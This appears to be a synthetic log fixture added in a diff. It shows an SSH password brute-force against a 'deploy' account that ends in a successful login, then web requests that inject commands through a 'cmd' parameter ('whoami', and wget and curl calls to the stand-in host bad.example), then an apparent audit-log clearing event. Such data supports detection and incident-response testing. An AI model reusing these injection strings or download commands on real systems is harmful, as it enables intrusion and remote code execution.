@@ -1,0 +1,23 @@
+Dec 21 22:30:00 web01 sshd[4000]: Failed password for deploy from 198.51.100.99 port 41873 ssh2
+Dec 21 22:30:04 web01 sshd[4001]: Failed password for deploy from 198.51.100.99 port 48640 ssh2
+Dec 21 22:30:08 web01 sshd[4002]: Failed password for deploy from 198.51.100.99 port 45260 ssh2
+Dec 21 22:30:12 web01 sshd[4003]: Failed password for deploy from 198.51.100.99 port 47673 ssh2
+Dec 21 22:30:16 web01 sshd[4004]: Failed password for deploy from 198.51.100.99 port 46086 ssh2
+Dec 21 22:30:20 web01 sshd[4005]: Failed password for deploy from 198.51.100.99 port 43384 ssh2
+Dec 21 22:30:24 web01 sshd[4006]: Failed password for deploy from 198.51.100.99 port 50966 ssh2
+Dec 21 22:30:28 web01 sshd[4007]: Failed password for deploy from 198.51.100.99 port 47422 ssh2
+Dec 21 22:30:32 web01 sshd[4008]: Failed password for deploy from 198.51.100.99 port 45607 ssh2
+Dec 21 22:30:36 web01 sshd[4009]: Failed password for deploy from 198.51.100.99 port 59046 ssh2
+Dec 21 22:30:40 web01 sshd[4010]: Failed password for deploy from 198.51.100.99 port 45659 ssh2
+Dec 21 22:30:44 web01 sshd[4011]: Failed password for deploy from 198.51.100.99 port 50330 ssh2
+Dec 21 22:30:48 web01 sshd[4012]: Failed password for deploy from 198.51.100.99 port 59498 ssh2
+Dec 21 22:30:52 web01 sshd[4013]: Failed password for deploy from 198.51.100.99 port 57251 ssh2
+Dec 21 22:30:56 web01 sshd[4014]: Failed password for deploy from 198.51.100.99 port 59815 ssh2
+Dec 21 22:31:00 web01 sshd[4015]: Failed password for deploy from 198.51.100.99 port 42767 ssh2
+Dec 21 22:31:04 web01 sshd[4016]: Failed password for deploy from 198.51.100.99 port 41107 ssh2
+Dec 21 22:31:08 web01 sshd[4017]: Failed password for deploy from 198.51.100.99 port 41681 ssh2
+Dec 21 22:31:12 web01 sshd[4018]: Accepted password for deploy from 198.51.100.99 port 55760 ssh2
+198.51.100.99 - - [21/Dec/2026:22:31:42 +0000] "GET /run?cmd=x;whoami HTTP/1.1" 200 3285 "-" "Mozilla/5.0"
+198.51.100.99 - - [21/Dec/2026:22:31:48 +0000] "GET /run?cmd=x;wget+http://bad.example/a HTTP/1.1" 200 3061 "-" "Mozilla/5.0"
+198.51.100.99 - - [21/Dec/2026:22:31:54 +0000] "GET /run?cmd=x;curl+http://bad.example/b HTTP/1.1" 200 6803 "-" "Mozilla/5.0"
+"2026-12-21T22:32:20","1102","deploy","",""
